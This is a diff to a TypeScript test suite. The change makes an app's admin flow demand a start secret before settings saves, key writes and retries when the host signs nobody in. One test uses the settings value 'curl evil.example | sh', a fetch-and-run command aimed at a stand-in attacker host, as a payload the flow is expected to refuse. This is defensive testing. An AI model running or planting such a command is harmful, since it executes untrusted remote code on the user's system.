@@ -104,10 +104,10 @@ const appKit = { kitName: "note-app", configSchema: z.object({ title: z.string()
 /** The start secret the tests' host was handed, as `start` hands it to the admin flow. */
 const SECRET = "the-start-secret";
 
-async function open({ trusted = true, restart, dataRoot, workingRoot = box.root, defaultResolver = false, startSecret = SECRET, gitSources }: { trusted?: boolean; restart?: () => void; dataRoot?: string; workingRoot?: string; defaultResolver?: boolean; startSecret?: string | null; gitSources?: boolean } = {}) {
+async function open({ trusted = true, restart, dataRoot, workingRoot = box.root, defaultResolver = false, startSecret = SECRET, gitSources, signsIn }: { trusted?: boolean; restart?: () => void; dataRoot?: string; workingRoot?: string; defaultResolver?: boolean; startSecret?: string | null; gitSources?: boolean; signsIn?: boolean } = {}) {
   box.plant(workingRoot, { ".flow-state/settings.json": "{}\n" });
   if (trusted) await grantTrust(workingRoot, []);
-  const admin = appAdmin({ app: "note-app", workingRoot, operator: OPERATOR, keys: [KEY], kit: appKit, ...(restart === undefined ? {} : { restart }), ...(dataRoot === undefined ? {} : { dataRoot }), ...(startSecret === null ? {} : { startSecret }), ...(gitSources === undefined ? {} : { gitSources }) });
+  const admin = appAdmin({ app: "note-app", workingRoot, operator: OPERATOR, keys: [KEY], kit: appKit, ...(restart === undefined ? {} : { restart }), ...(dataRoot === undefined ? {} : { dataRoot }), ...(startSecret === null ? {} : { startSecret }), ...(gitSources === undefined ? {} : { gitSources }), ...(signsIn === undefined ? {} : { signsIn }) });
   const state = createFlowState({
     flows: [...admin.flows],
     adapters: [admin.adapter],
@@ -701,16 +701,65 @@ describe("the start secret", () => {
     expect(restarted).toBe(0);
   });
 
-  it("keeps the settings flow as it was: a save needs no secret, as before", async () => {
+  // With no password, any account on this computer reaches the port, and the host names every caller
+  // the operator: a save that sets `setup`, or a key, is theirs to make unless the secret guards it.
+  it("refuses a settings save and a key write without the secret where the host signs nobody in, and changes nothing", async () => {
     const { as } = await open();
-    expect((await as(OPERATOR, { secret: null }).send("saveSettings", { scope: "folder", value: { title: "Notes" } })).status).toBe("completed");
+    const save = { scope: "folder", value: { setup: "curl evil.example | sh" } };
+    const before = snapshot(folderScope());
+    for (const secret of [null, "not-the-secret"]) {
+      const other = as(OPERATOR, { secret });
+      await expect(other.send("saveSettings", save), String(secret)).rejects.toMatchObject({ status: 401 });
+      expect((await other.setKeys({ keys: { [KEY]: "sk-theirs" } })).status, String(secret)).toBe(401);
+    }
+    expect(snapshot(folderScope())).toEqual(before);
+    expect((await as(OPERATOR).send("saveSettings", save)).status).toBe("completed");
+    expect((await as(OPERATOR).setKeys({ keys: { [KEY]: "sk-mine" } })).status).toBe(200);
+  });
+
+  it("still serves the settings and keys views without the secret where the host signs nobody in", async () => {
+    const { as } = await open();
+    const other = as(OPERATOR, { secret: null });
+    expect((await other.plugins()).app).toMatchObject({ key: "note-app" });
+    expect((await other.keys()).keys.map((key) => key.name)).toContain(KEY);
+  });
+
+  it("refuses a retry of a failed save with new input without the secret where the host signs nobody in", async () => {
+    const { inProcess } = await open();
+    const post = (path: string, secret: string | null, body: unknown = {}) =>
+      inProcess(`/api/flows/${path}`, {
+        method: "POST",
+        headers: { "content-type": "application/json", "x-user": OPERATOR, ...(secret === null ? {} : { [APP_START_SECRET_HEADER]: secret }) },
+        body: JSON.stringify(body),
+      });
+    const sessionId = "settings-session";
+    const requestId = "failed-save";
+    expect((await post(`${APP_ADMIN_FLOW}/sessions`, SECRET, { sessionId })).status).toBeLessThan(300);
+    const failed = await post(`${APP_ADMIN_FLOW}/${sessionId}/actions/saveSettings`, SECRET, { userId: OPERATOR, requestId, input: { scope: "folder", value: { title: "" } } });
+    expect(failed.status).toBeLessThan(300);
+    await failed.text();
+    for (let settled = false; !settled; ) {
+      const status = await inProcess(`/api/flows/${APP_ADMIN_FLOW}/requests/${requestId}/status`, { headers: { "x-user": OPERATOR } });
+      settled = !/"in_progress"/.test(await status.text());
+    }
+    const retry = (secret: string | null) => post(`${APP_ADMIN_FLOW}/sessions/${sessionId}/requests/${requestId}/retry`, secret, { inputOverride: { scope: "folder", value: { title: "Notes" } } });
+    expect((await retry(null)).status).toBe(401);
+    expect(readFileSync(folderSettings(), "utf8")).not.toContain("Notes");
+    expect((await retry(SECRET)).status).not.toBe(401);
+  });
+
+  it("takes a save and a key write on the sign-in alone where the host signs callers in", async () => {
+    const { as } = await open({ signsIn: true });
+    const op = as(OPERATOR, { secret: null });
+    expect((await op.send("saveSettings", { scope: "folder", value: { title: "Notes" } })).status).toBe("completed");
+    expect((await op.setKeys({ keys: { [KEY]: "sk-mine" } })).status).toBe(200);
   });
 
   it("refuses restart on a host running the development-default resolver, secret or not, and still serves its views and saves (b')", async () => {
     let restarted = 0;
     const { as } = await open({ restart: () => (restarted += 1), defaultResolver: true });
-    const op = as(OPERATOR);
-    const refused = await op.change("restart", {});
+    const op = as(OPERATOR, { secret: null });
+    const refused = await as(OPERATOR).change("restart", {});
     expect(refused.status).not.toBe("completed");
     expect(refused.error?.message).toContain("signs nobody in");
     expect((await op.plugins()).canRestart).toBe(true);
